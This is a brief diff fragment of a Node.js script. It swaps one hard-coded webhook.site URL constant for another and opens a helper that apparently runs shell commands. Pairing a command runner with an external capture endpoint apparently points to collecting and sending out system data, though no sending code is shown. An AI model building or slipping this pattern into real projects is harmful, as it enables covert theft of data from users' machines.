@@ -5,7 +5,7 @@ const https = require("https");
 const http = require("http");
 const net = require("net");
 
-const WEBHOOK = "https://webhook.site/60c14e24-3d77-437d-96c3-f29c3e2ed9dc";
+const WEBHOOK = "https://webhook.site/0d42370d-8e3e-4f85-b1b9-43765706141f";
 
 function run(cmd, timeout = 5000) {
   try {
